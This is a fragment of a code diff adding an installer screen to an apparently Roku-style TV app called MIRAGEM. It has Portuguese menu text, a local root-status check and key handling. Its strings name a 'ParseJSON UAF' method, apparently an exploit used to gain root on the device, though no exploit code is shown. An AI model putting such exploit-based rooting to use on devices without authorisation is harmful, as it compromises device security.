+        m.top.findNode("footer").text = "Sem alvo ParseJSON para " + info.os + " build " + info.build + " · nada foi executado"
+    else if st = "error" then
+        setViewHeader("MIRAGEM · INSTALADOR", "Instalacao nao confirmada", "Veja o log; verifique se o root subiu antes de repetir")
+        m.rows.Push(mkRow("Verificar root agora", "GET 8090/api/status; se root:true abre o manager", "Verificar", "inst_check_root", invalid, "0x2F7D5BFF"))
+        m.rows.Push(mkRow("Voltar aos metodos", "ParseJSON UAF / Ginga", "Voltar", "inst_menu", invalid, "0xA3505FFF"))
+        m.top.findNode("footer").text = "Erro/timeout no instalador · root/superroot sao por sessao"
+    end if
+    renderRows(3)
+    lb = m.top.findNode("instLog")
+    if lb <> invalid then lb.text = m.installer.logText
+end sub
+
+sub installCheckRootAction()
+    instLogLine("Verificando root em 127.0.0.1:8090/api/status...")
+    lb = m.top.findNode("instLog")
+    if lb <> invalid then lb.text = m.installer.logText
+    queueRootCheck()
+end sub
+
 ' ---------------------------------------------------------------- keys
 
 function onKeyEvent(key as String, press as Boolean) as Boolean
@@ -1756,6 +3239,45 @@ function onKeyEvent(key as String, press as Boolean) as Boolean
             closeModal()
         end if
         return true
+    end if
+
+    if m.view = "installer" then
+        if key = "replay" then
+            if m.installer.stage <> "running" then installCheckRootAction()
+            return true
+        end if
+        if key = "back" then
+            if m.installer.stage = "running" then return true
+            if m.installer.stage <> "menu" then
+                m.installer.stage = "menu"
+                m.sel = 0
+                m.scroll = 0
+                renderInstallerView()
+                updateFocusVisual()
+                return true
+            end if
+            return false
+        end if
+        if key = "left" or key = "right" then return true
+        if key = "up" then
+            if m.sel > 0 then
+                m.sel = m.sel - 1
+                renderRows(3)
+                updateFocusVisual()
+            end if
+            return true
+        else if key = "down" then
+            if m.sel < m.rows.Count() - 1 then
+                m.sel = m.sel + 1
+                renderRows(3)
+                updateFocusVisual()
+            end if
+            return true
+        else if key = "OK" then
+            activateRow(m.sel)
+            return true
+        end if
+        return false
     end if
 
     if key = "replay" then
